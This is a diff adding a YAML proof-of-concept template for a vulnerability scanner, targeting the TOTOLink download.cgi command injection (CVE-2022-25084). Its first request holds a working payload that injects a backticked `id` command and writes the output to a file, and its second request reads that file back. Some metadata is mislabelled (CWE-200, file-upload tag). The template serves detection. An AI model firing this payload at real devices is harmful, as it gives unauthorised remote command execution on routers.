@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3101
+CVEId: CVE-2022-25084
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /cgi-bin/downloadFlile.cgi?payload=%60id%3E../cmd.txt%60
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /cmd.txt
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: uid=
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: TOTOLink-多个设备-download.cgi-远程命令执行漏洞-CVE-2022-25084
+    Description: |-
+      TOTOLink 多个设备 download.cgi文件存在远程命令执行漏洞，攻击者通过构造特殊的请求可以获取服务器权限
+      按预期响应特征判定：响应包含特征串「uid=」即判定。 依据：公知CVE-2022-25084利用特征：downloadFlile.cgi payload参数反引号内命令执行，原文为`ls>../cmd.txt`（命令改id），第2步回读webroot下/cmd.txt验证id输出
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: '"totolink"'
+  en:
+    Name: TOTOLink--downloadcgi Exploitation (Response Signature)
+    Description: |-
+      Judged by expected response signature: "uid=".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: TOTOLink--downloadcgi
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2022-25084
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
